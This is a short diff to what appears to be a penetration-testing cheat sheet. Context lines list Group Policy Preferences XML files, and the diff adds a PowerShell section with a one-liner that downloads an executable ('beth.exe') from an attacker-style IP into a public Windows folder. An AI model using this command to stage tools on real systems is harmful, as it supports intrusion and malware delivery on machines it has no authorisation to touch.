@@ -123,3 +123,10 @@ Printers\Printers.xml: SharedPrinter Element
 Drives\Drives.xml: Element-Specific Attributes
 DataSources\DataSources.xml: Element-Specific Attributes
 ```
+
+## Powershell
+
+### Download a file
+```
+powershell -c (new-object System.Net.WebClient).DownloadFile('http://10.11.0.180/beth.exe','C:\Users\Public\beth.exe')
+```
